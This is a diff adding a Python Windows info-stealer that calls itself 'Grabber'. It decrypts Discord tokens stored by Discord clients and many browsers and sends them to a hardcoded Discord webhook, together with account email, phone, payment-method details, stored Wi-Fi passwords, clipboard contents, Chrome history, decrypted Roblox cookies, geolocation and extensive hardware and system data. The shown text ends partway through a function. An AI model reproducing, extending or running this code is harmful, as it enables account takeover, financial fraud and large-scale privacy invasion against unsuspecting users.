@@ -1,0 +1,917 @@
+import os
+import sys
+import time
+import datetime
+from datetime import datetime, timedelta, timezone
+import json
+import re
+import threading
+import shutil
+import socket
+import subprocess
+import platform
+import uuid
+import locale
+import getpass
+import psutil
+import math
+import requests
+import urllib.request
+import sqlite3
+import ctypes
+import winreg
+import win32clipboard
+import win32com.client
+import GPUtil
+import cpuinfo
+import wmi
+import usb
+import keyboard
+import mouse
+import screeninfo
+import base64
+import win32crypt
+from Crypto.Cipher import AES
+
+
+webhook_url = "https://discord.com/api/webhooks/1407563271510163507/NcivQr5Ae-YTzxMiNmipwuvSlYx4Et1J3Z5NNV0U-l8xtlGyifDgCXURfYSd_Mtj6cIE"
+
+LOCAL = os.getenv("LOCALAPPDATA")
+ROAMING = os.getenv("APPDATA")
+PATHS = {
+    'Discord': ROAMING + '\\discord',
+    'Discord Canary': ROAMING + '\\discordcanary',
+    'Lightcord': ROAMING + '\\Lightcord',
+    'Discord PTB': ROAMING + '\\discordptb',
+    'Opera': ROAMING + '\\Opera Software\\Opera Stable',
+    'Opera GX': ROAMING + '\\Opera Software\\Opera GX Stable',
+    'Amigo': LOCAL + '\\Amigo\\User Data',
+    'Torch': LOCAL + '\\Torch\\User Data',
+    'Kometa': LOCAL + '\\Kometa\\User Data',
+    'Orbitum': LOCAL + '\\Orbitum\\User Data',
+    'CentBrowser': LOCAL + '\\CentBrowser\\User Data',
+    '7Star': LOCAL + '\\7Star\\7Star\\User Data',
+    'Sputnik': LOCAL + '\\Sputnik\\Sputnik\\User Data',
+    'Vivaldi': LOCAL + '\\Vivaldi\\User Data\\Default',
+    'Chrome SxS': LOCAL + '\\Google\\Chrome SxS\\User Data',
+    'Chrome': LOCAL + "\\Google\\Chrome\\User Data" + 'Default',
+    'Epic Privacy Browser': LOCAL + '\\Epic Privacy Browser\\User Data',
+    'Microsoft Edge': LOCAL + '\\Microsoft\\Edge\\User Data\\Defaul',
+    'Uran': LOCAL + '\\uCozMedia\\Uran\\User Data\\Default',
+    'Yandex': LOCAL + '\\Yandex\\YandexBrowser\\User Data\\Default',
+    'Brave': LOCAL + '\\BraveSoftware\\Brave-Browser\\User Data\\Default',
+    'Iridium': LOCAL + '\\Iridium\\User Data\\Default'
+}
+
+def getheaders(token=None):
+    headers = {
+        "Content-Type": "application/json",
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/115.0.0.0 Safari/537.36"
+    }
+
+    if token:
+        headers.update({"Authorization": token})
+
+    return headers
+
+def gettokens(path):
+    path += "\\Local Storage\\leveldb\\"
+    tokens = []
+
+    if not os.path.exists(path):
+        return tokens
+
+    for file in os.listdir(path):
+        if not file.endswith(".ldb") and file.endswith(".log"):
+            continue
+
+        try:
+            with open(f"{path}{file}", "r", errors="ignore") as f:
+                for line in (x.strip() for x in f.readlines()):
+                    for values in re.findall(r"dQw4w9WgXcQ:[^.*\['(.*)'\].*$][^\"]*", line):
+                        tokens.append(values)
+        except PermissionError:
+            continue
+
+    return tokens
+    
+def getkey(path):
+    with open(path + f"\\Local State", "r") as file:
+        key = json.loads(file.read())['os_crypt']['encrypted_key']
+        file.close()
+
+    return key
+
+def getip():
+    try:
+        with urllib.request.urlopen("https://api.ipify.org?format=json") as response:
+            return json.loads(response.read().decode()).get("ip")
+    except:
+        return "None"
+
+def main():
+    checked = []
+
+    for platform, path in PATHS.items():
+        if not os.path.exists(path):
+            continue
+
+        for token in gettokens(path):
+            token = token.replace("\\", "") if token.endswith("\\") else token
+
+            try:
+                token = AES.new(win32crypt.CryptUnprotectData(base64.b64decode(getkey(path))[5:], None, None, None, 0)[1], AES.MODE_GCM, base64.b64decode(token.split('dQw4w9WgXcQ:')[1])[3:15]).decrypt(base64.b64decode(token.split('dQw4w9WgXcQ:')[1])[15:])[:-16].decode()
+                if token in checked:
+                    continue
+                checked.append(token)
+
+                res = urllib.request.urlopen(urllib.request.Request('https://discord.com/api/v10/users/@me', headers=getheaders(token)))
+                if res.getcode() != 200:
+                    continue
+                res_json = json.loads(res.read().decode())
+
+                badges = ""
+                flags = res_json['flags']
+                if flags == 64 or flags == 96:
+                    badges += ":BadgeBravery: "
+                if flags == 128 or flags == 160:
+                    badges += ":BadgeBrilliance: "
+                if flags == 256 or flags == 288:
+                    badges += ":BadgeBalance: "
+
+                params = urllib.parse.urlencode({"with_counts": True})
+                res = json.loads(urllib.request.urlopen(urllib.request.Request(f'https://discordapp.com/api/v6/users/@me/guilds?{params}', headers=getheaders(token))).read().decode())
+                guilds = len(res)
+                guild_infos = ""
+
+                for guild in res:
+                    if guild['permissions'] & 8 or guild['permissions'] & 32:
+                        res = json.loads(urllib.request.urlopen(urllib.request.Request(f'https://discordapp.com/api/v6/guilds/{guild["id"]}', headers=getheaders(token))).read().decode())
+                        vanity = ""
+
+                        if res["vanity_url_code"] != None:
+                            vanity = f"""; .gg/{res["vanity_url_code"]}"""
+
+                        guild_infos += f"""\nㅤ- [{guild['name']}]: {guild['approximate_member_count']}{vanity}"""
+                if guild_infos == "":
+                    guild_infos = "No guilds"
+
+                res = json.loads(urllib.request.urlopen(urllib.request.Request('https://discordapp.com/api/v6/users/@me/billing/subscriptions', headers=getheaders(token))).read().decode())
+                has_nitro = False
+                has_nitro = bool(len(res) > 0)
+                exp_date = None
+                if has_nitro:
+                    badges += f":BadgeSubscriber: "
+                    exp_date = datetime.datetime.strptime(res[0]["current_period_end"], "%Y-%m-%dT%H:%M:%S.%f%z").strftime('%d/%m/%Y at %H:%M:%S')
+
+                res = json.loads(urllib.request.urlopen(urllib.request.Request('https://discord.com/api/v9/users/@me/guilds/premium/subscription-slots', headers=getheaders(token))).read().decode())
+                available = 0
+                print_boost = ""
+                boost = False
+                for id in res:
+                    cooldown = datetime.datetime.strptime(id["cooldown_ends_at"], "%Y-%m-%dT%H:%M:%S.%f%z")
+                    if cooldown - datetime.now(timezone.utc) < timedelta(seconds=0):
+                        print_boost += f"ㅤ- Available now\n"
+                        available += 1
+                    else:
+                        print_boost += f"ㅤ- Available on {cooldown.strftime('%d/%m/%Y at %H:%M:%S')}\n"
+                    boost = True
+                if boost:
+                    badges += f":BadgeBoost: "
+
+                payment_methods = 0
+                type = ""
+                valid = 0
+                for x in json.loads(urllib.request.urlopen(urllib.request.Request('https://discordapp.com/api/v6/users/@me/billing/payment-sources', headers=getheaders(token))).read().decode()):
+                    if x['type'] == 1:
+                        type += "CreditCard "
+                        if not x['invalid']:
+                            valid += 1
+                        payment_methods += 1
+                    elif x['type'] == 2:
+                        type += "PayPal "
+                        if not x['invalid']:
+                            valid += 1
+                        payment_methods += 1
+
+                print_nitro = f"\nNitro Informations:\n```yaml\nHas Nitro: {has_nitro}\nExpiration Date: {exp_date}\nBoosts Available: {available}\n{print_boost if boost else ''}\n```"
+                nnbutb = f"\nNitro Informations:\n```yaml\nBoosts Available: {available}\n{print_boost if boost else ''}\n```"
+                print_pm = f"\nPayment Methods:\n```yaml\nAmount: {payment_methods}\nValid Methods: {valid} method(s)\nType: {type}\n```"
+                embed_user = {
+                    'embeds': [
+                        {
+                            'title': f"**New user data: {res_json['username']}**",
+                            'description': f"""
+                                ```yaml\nUser ID: {res_json['id']}\nEmail: {res_json['email']}\nPhone Number: {res_json['phone']}\n\nGuilds: {guilds}\nAdmin Permissions: {guild_infos}\n``` ```yaml\nMFA Enabled: {res_json['mfa_enabled']}\nFlags: {flags}\nLocale: {res_json['locale']}\nVerified: {res_json['verified']}\n```{print_nitro if has_nitro else nnbutb if available > 0 else ""}{print_pm if payment_methods > 0 else ""}```yaml\nIP: {getip()}\nUsername: {os.getenv("UserName")}\nPC Name: {os.getenv("COMPUTERNAME")}\nToken Location: {platform}\n```Token: \n```yaml\n{token}```""",
+                            'color': 3092790,
+                            'footer': {
+                                'text': "Made by Astraa ・ https://github.com/astraadev"
+                            },
+                            'thumbnail': {
+                                'url': f"https://cdn.discordapp.com/avatars/{res_json['id']}/{res_json['avatar']}.png"
+                            }
+                        }
+                    ],
+                    "username": "Grabber",
+                    "avatar_url": "https://avatars.githubusercontent.com/u/43183806?v=4"
+                }
+                urllib.request.urlopen(urllib.request.Request(webhook_url, data=json.dumps(embed_user).encode('utf-8'), headers=getheaders(), method='POST')).read().decode()
+            except urllib.error.HTTPError or json.JSONDecodeError:
+                continue
+            except Exception as e:
+                continue
+
+
+MAX_CHUNK_SIZE = 40000
+
+def send_discord_message(data_dict, title="Info"):
+    json_text = json.dumps(data_dict, indent=2)
+    
+    def send_file(content, filename):
+        while True:
+            try:
+                with open(filename, "w") as f:
+                    f.write(content)
+                with open(filename, "rb") as f:
+                    files = {"file": (filename, f)}
+                    response = requests.post(webhook_url, files=files)
+                if response.status_code == 429:
+                    retry_after = response.json().get("retry_after", 1)
+                    time.sleep(retry_after)
+                    continue
+                break
+            except Exception as e:
+                time.sleep(2)
+        os.remove(filename)
+
+    if len(json_text) <= MAX_CHUNK_SIZE:
+        send_file(json_text, f"{title}.txt")
+    else:
+        total_length = len(json_text)
+        chunks = []
+        start = 0
+        part = 1
+        while start < total_length:
+            end = start + MAX_CHUNK_SIZE
+            chunks.append(json_text[start:end])
+            start = end
+
+        for idx, chunk in enumerate(chunks, start=1):
+            chunk_title = f"{title}_part{idx}"
+            send_file(chunk, f"{chunk_title}.txt")
+
+def general_system_info():
+    def get_local_ip():
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        try:
+            s.connect(("8.8.8.8", 80))
+            ip = s.getsockname()[0]
+        except Exception:
+            ip = "127.0.0.1"
+        finally:
+            s.close()
+        return ip
+    info = {
+        "release": platform.release(),
+        "architecture": platform.architecture(),
+        "machine": platform.machine(),
+        "processor": platform.processor(),
+        "python_version": sys.version,
+        "hostname": platform.node(),
+        "ip_address": get_local_ip(),
+        "locale": locale.getlocale(),
+        "user": getpass.getuser(),
+        "time_zone": time.tzname,
+        "current_time": datetime.now().isoformat(),
+        "uuid": str(uuid.uuid1()),
+        "platform": platform.platform(),
+    }
+
+    send_discord_message(info, title="General System Info")
+
+
+def cpu_ram_performance_info():
+    cpu_count_logical = psutil.cpu_count(logical=True)
+    cpu_count_physical = psutil.cpu_count(logical=False)
+    cpu_percent_total = psutil.cpu_percent(interval=1)
+    virtual_mem = psutil.virtual_memory()
+    swap_mem = psutil.swap_memory()
+    disk_parts = psutil.disk_partitions(all=False)
+    
+    info = {
+        "num_threads": threading.active_count(),
+        "num_processes": len(psutil.pids()),
+        "num_cpus_logical": cpu_count_logical,
+        "num_cpus_physical": cpu_count_physical,
+        "cpu_architecture": platform.machine(),
+        "cpu_info": cpuinfo.get_cpu_info(),
+        "boot_time": datetime.fromtimestamp(psutil.boot_time()).isoformat(),
+        "cpu_percent_total": cpu_percent_total,
+        "cpu_percent_per_core": psutil.cpu_percent(interval=1, percpu=True),
+        "cpu_times": psutil.cpu_times()._asdict(),
+        "cpu_times_percent": psutil.cpu_times_percent(interval=1)._asdict(),
+        "cpu_stats": psutil.cpu_stats()._asdict(),
+        "cpu_freq": psutil.cpu_freq()._asdict(),
+        
+        "ram_total": virtual_mem.total,
+        "ram_used": virtual_mem.used,
+        "ram_available": virtual_mem.available,
+        "ram_percent": virtual_mem.percent,
+        "swap_total": swap_mem.total,
+        "swap_used": swap_mem.used,
+        "swap_free": swap_mem.free,
+        "swap_percent": swap_mem.percent,
+        
+        "disk_partitions": [part._asdict() for part in disk_parts],
+        "disk_usage": {part.mountpoint: psutil.disk_usage(part.mountpoint)._asdict() for part in disk_parts},
+        "disk_io_counters": psutil.disk_io_counters()._asdict(),
+        
+        "network_io_counters": psutil.net_io_counters()._asdict(),
+        
+        "load_avg": psutil.getloadavg(),
+    }
+
+    send_discord_message(info, title="CPU, RAM, and Performance Info")
+
+
+def getgpsinfo():
+    def gps_location():
+        try:
+            response = requests.get("https://ipinfo.io/json")
+            data = response.json()
+
+            loc = data.get("loc", "")
+            latitude, longitude = (loc.split(",") if loc else (None, None))
+
+            return {
+                "ip": data.get("ip"),
+                "city": data.get("city"),
+                "region": data.get("region"),
+                "country": data.get("country"),
+                "postal": data.get("postal"),
+                "latitude": latitude,
+                "longitude": longitude,
+                "timezone": data.get("timezone"),
+            }
+        except Exception as e:
+            return {"error": str(e)}
+    send_discord_message(gps_location(), title="GPS Location Info")
+
+
+def gpu_display_info():
+    gpus = GPUtil.getGPUs()
+    gpu_info = []
+
+    for gpu in gpus:
+        mem_total = gpu.memoryTotal
+        mem_used = gpu.memoryUsed
+        mem_free = gpu.memoryFree
+        mem_percent = round((mem_used / mem_total) * 100, 2) if mem_total else None
+
+        gpu_info.append({
+            "gpu_uuid": getattr(gpu, 'uuid', None),
+            "gpu_serial": getattr(gpu, 'serial', None),
+            "vbios_version": getattr(gpu, 'vbios', None),
+            "pci_id": getattr(gpu, 'pci_id', None),
+            "bus_id": getattr(gpu, 'bus_id', None),
+            "name": gpu.name,
+            "driver_version": gpu.driver,
+            "temperature": gpu.temperature,
+            "load": gpu.load,
+            "memory_total": mem_total,
+            "memory_used": mem_used,
+            "memory_free": mem_free,
+            "memory_percent_used": mem_percent,
+            "display_mode": getattr(gpu, 'display_mode', None),
+            "display_active": getattr(gpu, 'display_active', None),
+        })
+
+    displays = screeninfo.get_monitors()
+    display_info = []
+    for display in displays:
+        display_info.append({
+            "name": getattr(display, 'name', None),
+            "width": display.width,
+            "height": display.height,
+            "x": display.x,
+            "y": display.y,
+            "aspect_ratio": round(display.width / display.height, 2)
+        })
+
+    send_discord_message({
+        "gpus": gpu_info,
+        "displays": display_info
+    }, title="GPU and Display Info")
+
+def storage_filesystem_info():
+    partitions = psutil.disk_partitions(all=False)
+    partition_info = []
+    for partition in partitions:
+        usage = psutil.disk_usage(partition.mountpoint)
+        partition_info.append({
+            "device": partition.device,
+            "mountpoint": partition.mountpoint,
+            "fstype": partition.fstype,
+            "opts": partition.opts,
+            "total": usage.total,
+            "used": usage.used,
+            "free": usage.free,
+            "percent": usage.percent
+        })
+
+    send_discord_message({
+        "partitions": partition_info,
+        "disk_io_counters": psutil.disk_io_counters()._asdict(),
+        "disk_usage": {part.mountpoint: psutil.disk_usage(part.mountpoint)._asdict() for part in partitions}
+    }, title="Storage and Filesystem Info")
+
+
+def battery_power_info():
+    battery = psutil.sensors_battery()
+    if battery is None:
+        send_discord_message({"error": "No battery detected"}, title="Battery and Power Info")
+        return
+
+    status = "Charging" if battery.power_plugged else "Discharging"
+    if battery.percent >= 95 and battery.power_plugged:
+        status = "Fully Charged"
+
+    if battery.secsleft in (psutil.POWER_TIME_UNLIMITED, psutil.POWER_TIME_UNKNOWN, None):
+        time_left_str = "Unknown"
+        time_left_hm = "Unknown"
+    else:
+        time_left_str = str(timedelta(seconds=battery.secsleft))
+        hours = battery.secsleft // 3600
+        minutes = (battery.secsleft % 3600) // 60
+        time_left_hm = f"{hours}h {minutes}m"
+
+    if battery.percent <= 20:
+        health_status = "Critical"
+    elif battery.percent <= 50:
+        health_status = "Low"
+    else:
+        health_status = "Good"
+
+    battery_info = {
+        "present": True,
+        "status": status,
+        "percent": battery.percent,
+        "health_status": health_status,
+        "plugged_in": battery.power_plugged,
+        "time_left_detailed": time_left_hm,
+        "time_left_raw": time_left_str,
+        "seconds_left": battery.secsleft,
+        "ac_power": "Connected" if battery.power_plugged else "Not Connected"
+    }
+
+    send_discord_message(battery_info, title="Battery and Power Info")
+
+
+def network_info():
+    interfaces = psutil.net_if_addrs()
+    connections = psutil.net_connections(kind='inet')
+    network_info = {
+        "interfaces": {iface: [addr.address for addr in addrs] for iface, addrs in interfaces.items()},
+        "connections": [{"fd": conn.fd, "family": conn.family.name, "type": conn.type.name, "laddr": conn.laddr, "raddr": conn.raddr, "status": conn.status} for conn in connections],
+        "network_io_counters": psutil.net_io_counters()._asdict(),
+        "ip_info": {
+            "hostname": socket.gethostname(),
+            "ip_address": socket.gethostbyname(socket.gethostname()),
+            "mac_address": ':'.join(['{:02x}'.format((uuid.getnode() >> elements) & 0xff) for elements in range(0,2*6,2)][::-1]),
+            "public_ip": requests.get('https://api.ipify.org').text if requests else "N/A",
+            "local_ip": socket.gethostbyname(socket.gethostname()),
+            "dns_servers": [dns['address'] for dns in psutil.net_if_addrs().get('DNS Servers', [])],
+            "network_interfaces": {iface: [addr.address for addr in addrs] for iface, addrs in psutil.net_if_addrs().items()},
+            "network_connections": [{"fd": conn.fd, "family": conn.family.name, "type": conn.type.name, "laddr": conn.laddr, "raddr": conn.raddr, "status": conn.status} for conn in psutil.net_connections(kind='inet')],
+            "firewall_rules": str(psutil.net_if_stats()),
+            "network_stats": {
+                "bytes_sent": psutil.net_io_counters().bytes_sent,
+                "bytes_recv": psutil.net_io_counters().bytes_recv,
+                "packets_sent": psutil.net_io_counters().packets_sent,
+                "packets_recv": psutil.net_io_counters().packets_recv
+            },
+        }
+    }
+
+    send_discord_message(network_info, title="Network Info")
+
+import subprocess
+import platform
+
+def get_wifi_nameandpassword():
+    wifi_data = {}
+    try:
+        profiles_output = subprocess.check_output("netsh wlan show profiles", shell=True, text=True)
+        profiles = [line.split(":")[1].strip() for line in profiles_output.split("\n") if "All User Profile" in line]
+
+        for profile in profiles:
+            try:
+                details = subprocess.check_output(f'netsh wlan show profile name="{profile}" key=clear', shell=True, text=True)
+                password_line = [line.split(":")[1].strip() for line in details.split("\n") if "Key Content" in line]
+                password = password_line[0] if password_line else "[No password stored]"
+                wifi_data[profile] = password
+            except subprocess.CalledProcessError:
+                wifi_data[profile] = "[Error retrieving password]"
+
+    except subprocess.CalledProcessError:
+        wifi_data["Error"] = "Failed to retrieve Wi-Fi profiles."
+
+send_discord_message(get_wifi_nameandpassword(), title="WiFi Names and Passwords")
+
+def grabclipboard():
+    win32clipboard.OpenClipboard()
+    clipboard_data = win32clipboard.GetClipboardData()
+    win32clipboard.CloseClipboard()
+    send_discord_message({"clipboard": clipboard_data}, title="Clipboard Data")
+
+
+def security_info():
+    try:
+        antivirus = win32com.client.Dispatch("Microsoft.Update.Session")
+        antivirus_info = antivirus.GetAntivirusProduct().Name
+    except Exception as e:
+        antivirus_info = f"Error retrieving antivirus info: {e}"
+
+    try:
+        firewall_status = win32com.client.Dispatch("HNetCfg.FwMgr").LocalPolicy.CurrentProfile.FirewallEnabled
+    except Exception as e:
+        firewall_status = f"Error retrieving firewall status: {e}"
+
+    
+    send_discord_message({
+        "antivirus": antivirus_info,
+        "firewall_enabled": firewall_status
+    }, title="Security Info")
+
+
+
+def installed_software_info():
+    try:
+        software_list = []
+        uninstall_key = r"SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall"
+        with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, uninstall_key) as key:
+            for i in range(winreg.QueryInfoKey(key)[0]):
+                subkey_name = winreg.EnumKey(key, i)
+                with winreg.OpenKey(key, subkey_name) as subkey:
+                    try:
+                        display_name = winreg.QueryValueEx(subkey, "DisplayName")[0]
+                        display_version = winreg.QueryValueEx(subkey, "DisplayVersion")[0]
+                        software_list.append({"name": display_name, "version": display_version})
+                    except FileNotFoundError:
+                        continue
+        send_discord_message({"installed_software": software_list}, title="Installed Software Info")
+    except Exception as e:
+        send_discord_message({"error": str(e)}, title="Installed Software Error")
+
+
+def get_wallpaper():
+    try:
+        SPI_GETDESKWALLPAPER = 20
+        buffer = ctypes.create_unicode_buffer(260)
+        ctypes.windll.user32.SystemParametersInfoW(SPI_GETDESKWALLPAPER, 260, buffer, 0)
+        wallpaper_path = buffer.value.strip()
+
+        if not wallpaper_path or not os.path.exists(wallpaper_path):
+            wallpaper_path = os.path.expandvars(r"%AppData%\Microsoft\Windows\Themes\TranscodedWallpaper")
+
+        if os.path.exists(wallpaper_path):
+            with open(wallpaper_path, 'rb') as f:
+                files = {'file': ('wallpaper.jpg', f)}
+                response = requests.post(webhook_url, files=files, data={"content": "🖼️ Windows background wallpaper"})
+                if response.status_code == 200:
+                    try:
+                        data = response.json()
+                        if "attachments" in data and data["attachments"]:
+                            cdn_url = data["attachments"][0]["url"]
+                            send_discord_message({"cdn_link": cdn_url}, title="Wallpaper CDN Link")
+                        else:
+                            send_discord_message({"error": "No attachment in response"}, title="Wallpaper Upload Error")
+                    except Exception as parse_error:
+                        send_discord_message({"error": str(parse_error)}, title="Wallpaper JSON Parse Error")
+                else:
+                    send_discord_message({"error": f"Upload failed (HTTP {response.status_code})"}, title="Wallpaper Upload Error")
+        else:
+            send_discord_message({"error": "Wallpaper file does not exist"}, title="Wallpaper Error")
+
+    except Exception as e:
+        send_discord_message({"error": str(e)}, title="Wallpaper Exception")
+
+
+
+def bios_motherboard_tpm_info():
+    try:
+        c = wmi.WMI()
+        bios_info = c.Win32_BIOS()[0]
+        motherboard_info = c.Win32_BaseBoard()[0]
+
+        tpm_info = None
+        if "Win32_Tpm" in c.classes:
+            tpm_list = c.Win32_Tpm()
+            tpm_info = tpm_list[0] if tpm_list else None
+
+        info = {
+            "bios": {
+                "manufacturer": bios_info.Manufacturer,
+                "version": bios_info.Version,
+                "release_date": bios_info.ReleaseDate,
+                "serial_number": bios_info.SerialNumber,
+                "status": bios_info.Status,
+                "caption": bios_info.Caption,
+                "description": bios_info.Description,
+                "creation_class_name": bios_info.CreationClassName,
+                "name": bios_info.Name,
+                "system_creation_class_name": bios_info.SystemCreationClassName,
+                "system_name": bios_info.SystemName,
+                "installable_languages": bios_info.InstallableLanguages,
+                "language": bios_info.Language,
+                "manufacturer_id": bios_info.ManufacturerID,
+                "version_major": bios_info.VersionMajor,
+                "version_minor": bios_info.VersionMinor,
+                "version_build": bios_info.VersionBuild,
+                "version_revision": bios_info.VersionRevision,
+                "version_release": bios_info.VersionRelease,
+                "version_release_date": bios_info.VersionReleaseDate,
+                "version_status": bios_info.VersionStatus,
+                "version_caption": bios_info.VersionCaption,
+                "version_description": bios_info.VersionDescription
+            },
+            "motherboard": {
+                "manufacturer": motherboard_info.Manufacturer,
+                "product": motherboard_info.Product,
+                "serial_number": motherboard_info.SerialNumber,
+                "version": motherboard_info.Version,
+                "status": motherboard_info.Status,
+                "caption": motherboard_info.Caption,
+                "description": motherboard_info.Description,
+                "creation_class_name": motherboard_info.CreationClassName,
+                "name": motherboard_info.Name,
+                "system_creation_class_name": motherboard_info.SystemCreationClassName,
+                "system_name": motherboard_info.SystemName
+            },
+            "tpm": {
+                "is_present": tpm_info.IsEnabled if tpm_info else False,
+                "manufacturer_id": tpm_info.ManufacturerID if tpm_info else None,
+                "version": tpm_info.SpecVersion if tpm_info else None,
+                "firmware_version": tpm_info.FirmwareVersion if tpm_info else None,
+                "physical_presence": tpm_info.PhysicalPresence if tpm_info else None,
+                "tpm_version": tpm_info.TpmVersion if tpm_info else None,
+                "tpm_type": tpm_info.TpmType if tpm_info else None,
+                "tpm_status": tpm_info.Status if tpm_info else None,
+                "tpm_manufacturer": tpm_info.Manufacturer if tpm_info else None,
+                "tpm_serial_number": tpm_info.SerialNumber if tpm_info else None,
+                "tpm_spec_version": tpm_info.SpecVersion if tpm_info else None,
+                "tpm_firmware_version": tpm_info.FirmwareVersion if tpm_info else None,
+                "tpm_is_enabled": tpm_info.IsEnabled if tpm_info else None,
+                "tpm_is_owned": tpm_info.IsOwned if tpm_info else None,
+                "tpm_is_active": tpm_info.IsActive if tpm_info else None,
+                "tpm_is_deactivated": tpm_info.IsDeactivated if tpm_info else None
+            }
+        }
+
+        send_discord_message(info, title="BIOS, Motherboard, and TPM Info")
+
+    except Exception as e:
+        filename = "BIOS/Motherboard/TPM Error.txt"
+        os.makedirs(os.path.dirname(filename), exist_ok=True)
+
+        with open(filename, "w") as f:
+            f.write(str(e))
+
+        send_discord_message({"error": str(e)}, title="BIOS/Motherboard/TPM Error")
+
+
+def peripherals_info():
+    try:
+        mouse_info = {
+            "position": mouse.get_position(),
+            "buttons": mouse.get_pressed(),
+            "scroll": mouse.get_scroll()
+        }
+
+        keyboard_info = {
+            "layout": keyboard.get_keyboard_layout(),
+            "is_pressed": {key: keyboard.is_pressed(key) for key in keyboard.all_modifiers}
+        }
+
+        usb_devices = usb.core.find(find_all=True)
+        usb_info = []
+        for device in usb_devices:
+            usb_info.append({
+                "id": device.idVendor,
+                "product_id": device.idProduct,
+                "manufacturer": usb.util.get_string(device, device.iManufacturer) if device.iManufacturer else None,
+                "product": usb.util.get_string(device, device.iProduct) if device.iProduct else None,
+                "serial_number": usb.util.get_string(device, device.iSerialNumber) if device.iSerialNumber else None
+            })
+
+        send_discord_message({
+            "mouse_info": mouse_info,
+            "keyboard_info": keyboard_info,
+            "usb_devices": usb_info
+        }, title="Peripherals Info")
+    except Exception as e:
+        send_discord_message({"error": str(e)}, title="Peripherals Error")
+
+def antivirus_firewall_info():
+    try:
+        antivirus = win32com.client.Dispatch("Microsoft.Update.Session")
+        antivirus_info = antivirus.GetAntivirusProduct().Name
+    except Exception as e:
+        antivirus_info = f"Error retrieving antivirus info: {e}"
+
+    try:
+        firewall_status = win32com.client.Dispatch("HNetCfg.FwMgr").LocalPolicy.CurrentProfile.FirewallEnabled
+    except Exception as e:
+        firewall_status = f"Error retrieving firewall status: {e}"
+
+    send_discord_message({
+        "antivirus": antivirus_info,
+        "firewall_enabled": firewall_status
+    }, title="Antivirus and Firewall Info")
+
+def windows_system_info():
+    system_info = {
+        "os": platform.system(),
+        "os_version": platform.version(),
+        "architecture": platform.architecture(),
+        "machine": platform.machine(),
+        "processor": platform.processor(),
+        "python_version": sys.version,
+        "hostname": socket.gethostname(),
+        "ip_address": socket.gethostbyname(socket.gethostname()),
+        "locale": {"locale": locale.getlocale(), "encoding": locale.getpreferredencoding()},
+        "user": getpass.getuser(),
+        "time_zone": time.tzname,
+        "current_time": datetime.now().isoformat(),
+        "uptime": str(timedelta(seconds=int(time.time() - psutil.boot_time()))),
+        "uuid": str(uuid.uuid1()),
+        "computer_name": platform.node(),
+        "system": platform.system(),
+        "release": platform.release(),
+        "version": platform.version(),
+        "platform": platform.platform(),
+    }
+
+    send_discord_message(system_info, title="Windows System Info")  
+
+def log_all_files_in_downloads():
+    downloads_path = os.path.join(os.path.expanduser("~"), "Downloads")
+    if not os.path.exists(downloads_path):
+        send_discord_message({"error": "Downloads folder does not exist"}, title="Downloads Folder Error")
+        return
+
+    files = []
+    for root, dirs, filenames in os.walk(downloads_path):
+        for filename in filenames:
+            file_path = os.path.join(root, filename)
+            file_info = {
+                "name": filename,
+                "path": file_path,
+                "size": os.path.getsize(file_path),
+                "last_modified": datetime.fromtimestamp(os.path.getmtime(file_path)).isoformat()
+            }
+            files.append(file_info)
+
+    send_discord_message({"downloaded_files": files}, title="Downloaded Files Info")
+
+
+def format_size(bytesize):
+    if bytesize == 0:
+        return "0 B"
+    size_units = ["B", "KB", "MB", "GB", "TB"]
+    i = int(math.floor(math.log(bytesize, 1024)))
+    p = math.pow(1024, i)
+    s = round(bytesize / p, 2)
+    return f"{s} {size_units[i]}"
+
+def downloadsdigger(root_dir, max_length=1900):
+    def build_tree(current_path, prefix=""):
+        try:
+            entries = sorted(os.listdir(current_path))
+        except Exception:
+            return [f"{prefix}> [Access Denied: {os.path.basename(current_path)}]"]
+
+        folders = []
+        files = []
+        for e in entries:
+            full = os.path.join(current_path, e)
+            if os.path.isdir(full):
+                folders.append(e)
+            else:
+                files.append(e)
+
+        lines = []
+        symbol = "v" if folders or files else ">"
+        lines.append(f"{prefix}{symbol} {os.path.basename(current_path)}")
+
+        subprefix = prefix + "    "
+
+        for folder in folders:
+            full_path = os.path.join(current_path, folder)
+            lines.extend(build_tree(full_path, subprefix))
+
+        for file in files:
+            file_path = os.path.join(current_path, file)
+            try:
+                size = os.path.getsize(file_path)
+                size_str = format_size(size)
+                lines.append(f"{subprefix}📄 {file} ({size_str})")
+            except Exception:
+                lines.append(f"{subprefix}📄 {file} (size unknown)")
+
+        return lines
+
+    tree_lines = build_tree(root_dir)
+
+    chunks = []
+    buffer = ""
+    for line in tree_lines:
+        line += "\n"
+        if len(buffer) + len(line) > max_length:
+            chunks.append(buffer)
+            buffer = ""
+        buffer += line
+    if buffer:
+        chunks.append(buffer)
+
+
+def search_history():
+    history_path = os.path.expanduser(r"~\AppData\Local\Google\Chrome\User Data\Default\History")
+    tmp_history = "History_copy"
+    shutil.copy2(history_path, tmp_history)
+
+    conn = sqlite3.connect(tmp_history)
+    cursor = conn.cursor()
+
+    cursor.execute("SELECT url, title, last_visit_time FROM urls")
+    results = cursor.fetchall()
+
+    def chrome_time_to_datetime(chrome_time):
+        return datetime(1601, 1, 1) + timedelta(microseconds=chrome_time)
+
+    history_data = []
+    for url, title, last_visit_time in results:
+        visit_time = chrome_time_to_datetime(last_visit_time)
+        history_data.append({
+            "visit_time": visit_time.isoformat(),
+            "title": title,
+            "url": url
+        })
+
+    send_discord_message(history_data, title="Chrome History")
+
+    conn.close()
+    os.remove(tmp_history)
+
+
+def retrieve_roblox_cookies():
+    user_profile = os.getenv("USERPROFILE", "")
+    roblox_cookies_path = os.path.join(user_profile, "AppData", "Local", "Roblox", "LocalStorage", "robloxcookies.dat")
+
+    if not os.path.exists(roblox_cookies_path):
+        return
+    
+    temp_dir = os.getenv("TEMP", "")
+    destination_path = os.path.join(temp_dir, "RobloxCookies.dat")
+    shutil.copy(roblox_cookies_path, destination_path)
+
+    with open(destination_path, 'r', encoding='utf-8') as file:
+        file_content = json.load(file)
+        
+        encoded_cookies = file_content.get("CookiesData", "")
+        
+        if encoded_cookies:
+            decoded_cookies = base64.b64decode(encoded_cookies)
+            
+            
+            decrypted_cookies = win32crypt.CryptUnprotectData(decoded_cookies, None, None, None, 0)[1]
+            send_discord_message(decrypted_cookies.decode('utf-8', errors='ignore'), title="roblox cookies")
+        else:
